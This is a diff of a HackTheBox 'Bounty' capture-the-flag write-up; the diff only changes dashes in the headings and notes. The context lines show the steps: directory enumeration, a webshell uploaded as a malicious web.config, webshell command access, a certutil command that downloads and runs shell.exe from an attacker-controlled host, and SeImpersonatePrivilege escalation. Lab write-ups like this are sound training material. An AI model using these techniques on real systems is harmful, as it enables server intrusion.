@@ -1,4 +1,4 @@
-# Bounty — HackTheBox
+# Bounty - HackTheBox
 
 | Field | Detail |
 |---|---|
@@ -31,19 +31,19 @@ gobuster dir -u http://10.129.5.50 -w /usr/share/wordlists/dirb/common.txt -x as
 
 Key findings: `/transfer.aspx` (upload form), `/uploadedfiles/` (destination directory).
 
-## Initial Access — web.config Upload
+## Initial Access - web.config Upload
 
 `/transfer.aspx` blocks `.aspx` but not `.config`. IIS 7.5 processes `web.config` via `asp.dll`. A malicious `web.config` with an embedded ASP webshell is uploaded undetected.
 
 Payload source: https://github.com/swisskyrepo/PayloadsAllTheThings
 
 ```
-# Access webshell — note capital U
+# Access webshell - note capital U
 http://10.129.5.50/UploadedFiles/web.config?cmd=whoami
 # bounty\merlin
 ```
 
-> The machine auto-deletes uploaded files every few minutes — re-upload as needed.
+> The machine auto-deletes uploaded files every few minutes - re-upload as needed.
 
 ## Reverse Shell
 
@@ -58,7 +58,7 @@ certutil -urlcache -f http://10.10.15.48:8080/shell.exe C:\Windows\Temp\shell.ex
 C:\Windows\Temp\shell.exe
 ```
 
-## Privilege Escalation — SeImpersonatePrivilege
+## Privilege Escalation - SeImpersonatePrivilege
 
 ```
 whoami /priv
@@ -75,5 +75,5 @@ run
 
 ## Lessons Learned
 
-- Upload filters must be **whitelists**, not blacklists — `.config` is as dangerous as `.aspx`
+- Upload filters must be **whitelists**, not blacklists - `.config` is as dangerous as `.aspx`
 - `SeImpersonatePrivilege` chain: churrasco (2003) → JuicyPotato (2008–2016) → RoguePotato/PrintSpoofer (modern)
